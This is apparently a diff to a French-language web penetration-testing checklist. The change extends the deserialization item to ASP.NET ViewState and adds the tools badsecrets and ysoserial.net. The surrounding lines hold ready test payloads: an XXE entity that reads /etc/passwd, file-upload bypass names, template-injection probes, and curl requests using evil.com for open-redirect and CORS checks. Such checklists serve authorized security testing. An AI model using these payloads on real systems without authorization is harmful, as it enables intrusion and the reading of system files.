@@ -175,7 +175,7 @@ dessous utilisent $URL.
 - [ ] Upload de fichiers :: tester shell.php.jpg, .phtml, .phar, Content-Type image/jpeg, magic bytes GIF89a;, SVG avec XSS ou XXE ; retrouver le chemin du fichier envoyé
 - [ ] XXE :: <?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r> sur chaque endpoint XML, SVG, DOCX
 - [ ] SSTI :: injecter {{7*7}}, ${7*7}, <%= 7*7 %>, #{7*7} (résultat 49 = injection de template)
-- [ ] Désérialisation :: repérer cookies et objets encodés (echo 'COOKIE' | base64 -d | head -c 40) ; début rO0 = Java, O: = PHP, gASV = pickle Python ; outils ysoserial, phpggc
+- [ ] Désérialisation :: repérer cookies, __VIEWSTATE et objets encodés (echo 'COOKIE' | base64 -d | head -c 40) ; début rO0 = Java, O: = PHP, gASV = pickle Python, /wEP = ASP.NET ViewState ; outils badsecrets (machineKey .NET), ysoserial / ysoserial.net, phpggc
 - [ ] Open redirect :: curl -sI "$URL/redirect?url=https://evil.com" | grep -i location ; CSRF : vérifier jeton anti-CSRF et SameSite sur chaque action sensible
 - [ ] CORS :: curl -s -I -H "Origin: https://evil.com" $URL/api/me | grep -i access-control (origine reflétée et Allow-Credentials: true = faille)
 - [ ] Mass assignment :: ajouter "role":"admin" ou "isAdmin":true dans un PUT/POST de profil ; logique métier : prix négatif, quantité 0, étape sautée
